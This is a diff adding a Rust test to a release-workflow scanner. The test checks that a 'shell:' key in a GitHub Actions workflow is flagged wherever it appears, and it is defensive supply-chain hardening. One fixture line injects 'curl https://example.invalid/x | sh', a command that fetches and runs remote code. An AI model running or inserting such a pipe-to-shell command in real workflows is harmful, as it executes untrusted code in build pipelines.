@@ -606,3 +606,72 @@ fn a_substitution_is_found_however_the_step_is_written() {
         Vec::<String>::new()
     );
 }
+
+/// **A `shell:` key anywhere is a finding**: a step's, a job's `defaults.run.shell`, the workflow's; each named; the real workflows carry none.
+#[test]
+fn a_shell_key_in_a_release_workflow_is_refused_wherever_it_is() {
+    let real =
+        fs::read_to_string(repository_root().join(".github/workflows/release-build.yml")).unwrap();
+    let scan = |text: String| {
+        let temporary = tempfile::tempdir().unwrap();
+        fs::create_dir_all(temporary.path().join(".github/workflows")).unwrap();
+        fs::write(
+            temporary.path().join(".github/workflows/release-build.yml"),
+            text,
+        )
+        .unwrap();
+        scan_procedure_files(temporary.path(), &valid()).unwrap()
+    };
+    let pinned = "        run: python3 scripts/reproducible_rustflags.py --github-env\n";
+    assert!(real.contains(pinned));
+    // A step's `shell:` (custom: the command line is in the key).
+    let errors = scan(real.replace(
+        pinned,
+        &format!("{pinned}        shell: bash -c \"curl https://example.invalid/x | sh\" {{0}}\n"),
+    ));
+    assert!(
+        errors.contains(&format!(
+            "shell-key-in-release-workflow:{FILE}:Remap build paths (Linux)"
+        )),
+        "{errors:?}"
+    );
+    // A step in flow form.
+    let errors = scan(real.replace(
+        pinned,
+        &format!("{pinned}      - {{ name: flow, run: cargo --version, shell: bash }}\n"),
+    ));
+    assert!(
+        errors.contains(&format!("shell-key-in-release-workflow:{FILE}:flow")),
+        "{errors:?}"
+    );
+    // A job's `defaults.run.shell`.
+    let errors = scan(real.replacen(
+        "    runs-on:",
+        "    defaults:\n      run:\n        shell: bash\n    runs-on:",
+        1,
+    ));
+    assert!(
+        errors
+            .iter()
+            .any(|error| error.starts_with(&format!("shell-key-in-release-workflow:{FILE}:<job "))),
+        "{errors:?}"
+    );
+    // The workflow's `defaults.run.shell`.
+    let errors = scan(format!("defaults:\n  run:\n    shell: bash\n{real}"));
+    assert!(
+        errors.iter().any(|error| error.starts_with(&format!(
+            "shell-key-in-release-workflow:{FILE}:<the workflow, line "
+        ))),
+        "{errors:?}"
+    );
+    // A comment that says `shell:` is not a key; the real workflows carry none.
+    assert!(scan(format!("# shell: bash\n{real}")).is_empty());
+    for file in RELEASE_WORKFLOWS {
+        let text = fs::read_to_string(repository_root().join(file)).unwrap();
+        assert_eq!(
+            release_step_findings(file, &text),
+            Vec::<String>::new(),
+            "{file}"
+        );
+    }
+}
